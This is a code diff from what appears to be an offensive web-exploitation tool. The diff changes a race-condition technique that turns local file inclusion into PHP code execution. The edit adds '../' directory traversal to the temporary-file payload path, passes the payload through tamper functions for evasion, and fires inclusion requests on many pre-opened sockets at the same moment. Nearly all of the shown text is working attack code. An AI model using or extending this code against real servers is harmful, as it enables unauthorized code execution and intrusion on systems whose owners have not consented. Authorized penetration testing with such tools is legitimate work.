@@ -316,7 +316,7 @@ class RaceConditionTechnique(BaseTechnique):
             # Fire LFI on all pre-connected sockets simultaneously
             return self._fire_preconnected_lfi(
                 lfi_conns, lfi_req, marker, php_code,
-                http_method, param_name, tmp_name,
+                http_method, param_name, self._last_lfi_target,
                 read_only_flag=read_only_flag)
         except KeyboardInterrupt:
             return 'Q'
@@ -329,13 +329,23 @@ class RaceConditionTechnique(BaseTechnique):
                     pass
 
     def _build_lfi_request(self, tmp_name, parts, idx, http_method):
-        """Build the raw HTTP request for the LFI include."""
+        """Build the raw HTTP request for the LFI include.
+
+        Returns ``(request_bytes, lfi_target)`` where *lfi_target*
+        is the payload path with traversal applied (for display).
+        """
         from lib.tamper import apply_tampers
         from lib.techniques.base import combine_injection
 
         cfg = self.config
         target = cfg.target.parsed_url
-        full_payload = cfg.prefix + tmp_name + cfg.suffix
+        if cfg.found_move:
+            traversal = '../' * cfg.found_move
+            lfi_target = traversal + tmp_name.lstrip('/')
+        else:
+            lfi_target = tmp_name
+        self._last_lfi_target = lfi_target
+        full_payload = cfg.prefix + lfi_target + cfg.suffix
         full_payload = apply_tampers(cfg.tamper_names, full_payload)
         test_case = combine_injection(full_payload, idx, parts)
 
